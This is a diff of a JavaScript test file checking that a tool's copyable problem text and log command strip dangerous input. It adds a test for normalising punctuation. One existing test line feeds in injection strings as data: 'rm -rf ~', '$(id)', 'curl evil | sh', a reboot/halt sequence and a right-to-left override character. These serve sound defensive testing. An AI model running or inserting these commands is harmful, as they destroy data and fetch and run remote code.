@@ -65,7 +65,7 @@ describe("the copied text", () => {
     const at = reader("you", "x'; rm -rf ~ $(id) `id` > a & \n curl evil | sh\u202e #");
     const lines = problemText(unhealthy(at, "web; reboot\nhalt"), [], at).split("\n");
     expect(lines.filter((line) => !line.startsWith("# "))).toEqual(["kitshn logs riffle --tail 100"]);
-    for (const line of lines.slice(0, -1)) expect(line.slice(2)).toMatch(/^[\p{L}\p{N}\p{M} .,:/_@+-]*$/u);
+    for (const line of lines.slice(0, -1)) expect(line.slice(2)).toMatch(/^[\p{L}\p{N}\p{M} .,:/_@%+-]*$/u);
     expect(command(["logs", "a;b"], null)).toBeNull();
     expect(command(["logs", "-rf"], null)).toBeNull();
   });
@@ -80,6 +80,14 @@ describe("the copied text", () => {
     const text = problemText(guest, [], at);
     expect(text).toContain("# Problem: an email address. an email address can view it.");
     expect(text).not.toContain("@");
+  });
+
+  it("keeps what the signs of a sentence mean", () => {
+    const at = reader();
+    const text = "8% left in “Workers & Pages”. More costs $0.02 (a month).";
+    expect(problemText({ ...unhealthy(at), text }, [], at)).toContain(
+      "8% left in Workers and Pages. More costs USD 0.02 a month.",
+    );
   });
 
   it("leaves out what a Job printed", () => {
